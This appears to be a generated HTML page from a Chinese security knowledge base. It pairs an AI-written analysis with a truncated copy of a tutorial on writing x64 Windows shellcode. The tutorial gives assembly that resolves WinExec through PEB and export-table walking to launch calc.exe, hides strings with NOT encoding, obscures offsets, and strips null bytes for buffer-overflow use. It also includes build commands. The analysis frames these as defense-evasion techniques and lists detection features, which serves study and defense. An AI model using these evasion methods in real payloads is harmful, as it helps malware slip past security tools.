@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Windows x64 ShellCode开发 第二章：x64汇编细节与动态API调用编写 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Windows x64 ShellCode开发 第二章：x64汇编细节与动态API调用编写</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：WIndows x64 ShellCode开发 第二章 x64汇编细节与动态API调用编写</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-03-06
+ · 作者：OneBlanks · <a href="https://xz.aliyun.com/news/91690" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">二进制安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：防御规避        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+本文是《Windows x64 ShellCode开发》系列教程第二章（发布于2026-03-06），原始标签为二进制安全。文章并非针对特定攻击事件的分析，而是面向红队/免杀场景的ShellCode开发技术教程，核心主题是消除ShellCode静态特征与实现动态API解析，属于典型的防御规避（Defense Evasion）技术范畴，与APT载荷、Cobalt Strike类ShellCode加载器的免杀对抗技术同源。
+
+【时间线】
+- 第一章：实现基础ShellCode（WinExec弹calc计算器），存在明文字符串与空字节等缺陷
+- 第二章（本文）：针对静态特征暴露问题，引入位运算编码消除字符串、隐藏硬编码偏移、消除零坏字符、动态API调用四类规避技术
+
+【攻击原理】
+1. 字符串特征消除：原始ShellCode经strings命令可提取WinExec、calc.exe等明文字符串，构成静态检测（特征码/YARA规则）的明显特征。采用NOT按位取反编码，存储时写入编码值（如0xFF9C9A87BA9196A8），运行时执行not rax指令解码还原，使编译产物中不存在可读字符串（对应ATT&amp;CK T1027混淆文件或信息）。
+2. 硬编码偏移隐藏：将导出表偏移0x88的硬编码改为移位运算构造（mov cl,0x11; shl rcx,3，即0x11&lt;&lt;3=0x88），规避基于特征码的静态匹配。
+3. 零坏字符消除：缓冲区溢出利用场景中\x00会被字符串复制函数截断导致ShellCode执行失败。采用xor寄存器清零、xor+inc构造小整数、0x90占位配合shl/shr移位复原字符串、16位0x88ff右移8位构造偏移等手法，确保字节序列无空字节。
+4. 动态API调用：完整实现运行时API解析链，规避导入表（IAT）依赖——通过GS段寄存器访问PEB（gs:0x60）→ PEB-&gt;Ldr（+0x18）→ InLoadOrderModuleList（+0x10）遍历定位kernel32.dll基址（+0x30）→ PE头e_lfanew（+0x3C）→ 导出表数据目录（+0x88）→ AddressOfNames（+0x20）与AddressOfFunctions（+0x1C）暴力遍历匹配函数名 → 解析GetProcAddress → 动态获取LoadLibraryA/ExitProcess → LoadLibraryA加载user32.dll并解析MessageBoxA调用，实现全运行时API解析。
+
+【攻击详情】
+文章给出两套完整汇编实现：WinExec弹计算器ShellCode（NOT编码字符串+导出表遍历定位函数地址）与MessageBoxA弹窗ShellCode（完整动态API解析链，含栈16字节对齐、sub rsp预留影子空间等x64 ABI处理），并附C语言加载器：VirtualAlloc申请PAGE_EXECUTE_READWRITE可执行内存 → memcpy复制ShellCode → 函数指针跳转执行，配合SIGSEGV/SIGILL信号处理。编译流程为nasm -f win64 + gcc -m64 -nostartfiles，最终通过objdump反汇编提取纯ShellCode字节序列（约500字节）供加载器执行。
+
+【攻击特征】（检测视角）
+- strings扫描编译产物无任何输出，字符串全部经位运算编码隐藏
+- ShellCode字节序列中无\x00空字节，可安全用于缓冲区溢出注入
+- 无静态导入表依赖，全部API经PEB+导出表在运行时动态解析，静态分析无法直接识别其API调用集合
+- 通过GS段寄存器+PEB-&gt;Ldr-&gt;InLoadOrderModuleList链定位模块，无GetModuleHandle等静态调用痕迹
+- 导出表逆向遍历（jecxz计数循环）+int3断点兜底的错误处理模式
+- 加载器侧行为特征：RWX内存分配+memcpy+立即执行的行为链，可被EDR内存扫描与行为检测（监控可执行内存分配与执行链）捕获
+
+该系列技术与主流免杀框架及ShellCode加载器所用规避手法高度一致，对主机侧防御方理解静态规避原理、构建对应检测规则（如内存扫描、行为链检测、导出表遍历行为监控）具有参考价值。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:59:17</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>WIndows x64 ShellCode开发 第二章 x64汇编细节与动态API调用编写</p>
+    <div class="analysis" style="white-space:pre-wrap;">WIndows x64 ShellCode开发 第二章 x64汇编细节与动态API调用编写
+在ShellCode开发中原生无更改的ShellCode特征没有隐藏，并且还存在一些影响稳定性的因素（空字节等）。最好是将第一章命令仔细看完然后再来这一章，因为已经写过一遍的缘故，其中代码可以只会将重要部分进行注释，并专注于逻辑讲解
+一、x64汇编细节处理
+（一）、位命令消除编译链接产生的字符串
+用
+strings
+命令查看一下我们前面章节弹
+calc
+计算器的ShellCode，发现很明显的存在两个字符串，
+WinExec
+与
+calc.exe
+，这让我们的ShellCode在静态规避方面是十分弱势的，但是我们可以使用汇编中的位命令进行消除与规避。
+strings winexec.exe
+我们使用
+NOT(按位取反)
+命令，在汇编存储的时候使用
+编码值
+，运行时执行
+not rax
+即
+mov rax,字符串Hex
+    |
+    |
+    ↓
+mov rax,字符串Hex的NOT编码值
+not rax
+实例（我们可以用WIndows带的计算器进行编码运算）
+mov rax,0xFF9C9A87BA9196A8     ; WinExec\0 编码值
+not rax
+
+mov rax,0x9A879AD19C939E9C    ;  calc.exe 编码值
+not rax
+汇编代码
+BITS 64
+SECTION .text
+global main
+
+main:
+    sub rsp, 0x28
+    and rsp, 0xFFFFFFFFFFFFFFF0          ; x64 必须 16 字节对齐
+
+    xor rcx, rcx
+    mov rax, [gs:0x60]            		 ; PEB
+    mov rax, [rax + 0x18]                ; PEB-&gt;Ldr
+    mov rsi, [rax + 0x10]				; 加载顺序模块链表地址
+    mov rsi, [rsi]
+    mov rsi, [rsi]
+    mov rbx, [rsi + 0x30]                ; kernel32.dll base
+    mov r8, rbx
+
+    mov ebx, [rbx + 0x3C]
+    add rbx, r8
+    mov edx,[rbx+0x88]		; PE头+可选头的偏移0x88处是&#34;导出表数据目录项&#34;
+    add rdx, r8
+    mov r10d, [rdx + 0x14]
+    xor r11, r11
+    mov r11d, [rdx + 0x20]
+    add r11, r8
+    mov rcx, r10
+    mov rax, 0xFF9C9A87BA9196A8          ; ← 计算器算出的 NOT(&#34;WinExec\0&#34;)
+    not rax                              ; 解码 → &#34;WinExec\0&#34;
+    push rax
+    mov rdi, rsp                    
+    add rsp, 8                          
+
+kernel32findfunction:
+    jecxz FunctionNameNotFound
+    xor ebx, ebx
+    mov ebx, [r11 + rcx*4]
+    add rbx, r8
+    dec rcx
+    mov r9, qword [rdi]                  ; 用 rdi 比较
+    cmp [rbx], r9
+    jz FunctionNameFound
+    jnz kernel32findfunction
+
+FunctionNameNotFound:
+    int3
+
+FunctionNameFound:
+    inc ecx
+    xor r11, r11
+    mov r11d, [rdx + 0x1c]
+    add r11, r8
+    mov r15d, [r11 + rcx*4]
+    add r15, r8                          ; r15 = WinExec 地址
+
+    xor rax, rax
+    push rax                             ; 先压 \0
+    mov rax, 0x9A879AD19C939E9C          ; ← 计算器算出的 NOT(&#34;calc.exe&#34;)
+    not rax                              ; 解码 → &#34;calc.exe&#34;
+    push rax
+    mov rcx, rsp                         ; rcx = &#34;calc.exe\0&#34;
+    mov rdx,1                        
+    sub rsp, 0x30                        
+    call r15
+nasm.exe -f win64 winexec.asm
+gcc -m64 -o winexec.exe winexec.obj -lkernel32 -nostartfiles
+编译链接后再用
+Strings
+查看
+winexec.exe
+的字符串
+strings winexec.exe
+可以发现没有任何的输出，这就说明我们成功移除了汇编编译链接后产生的字符串
+（二）、隐藏硬编码偏移
+xor rcx, rcx       ; rcx = 0
+mov cl, 0x11       ; cl = 0x11 (低8位)
+shl rcx, 3         ; 0x11 &lt;&lt; 3 = 0x88 (左移3位 = 乘以8)
+mov edx, [rbx + rcx] ; edx = [rbx + 0x88]
+mov edx,[rbx+0x88] 	; PE头+可选头的偏移0x88处是&#34;导出表数据目录项&#34;
+两者执行结果一致，但是前一个命令利用移位指令隐藏了
+[访问 0x88 偏移]
+的硬编码
+（三）、移除零坏字符
+当我们使用一些汇编指令的时候，最终会在代码中产生不少的空字节，如果我们将ShellCode应用在缓冲区溢出处，代码中存在的
+\x00
+会直接被截断导致程序错误，再一个就是当进行字符串复制等操作时，函数一旦遇到
+\x00
+直接停止，整个程序也会崩溃。
+下面则讲一下最常见的汇编处理方法
+：
+寄存器清零操作
+mov eax, 0	; 	原始写法
+xor rax, rax	; 消除写法
+设置小整数1操作
+mov edx, 1	； 原始写法
+xor rdx, rdx
+inc rdx		; 消除写法
+无用跳转命令
+js label1	; 如果说标签就在下一行命令就不用写多余的跳转命令了
+jm
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
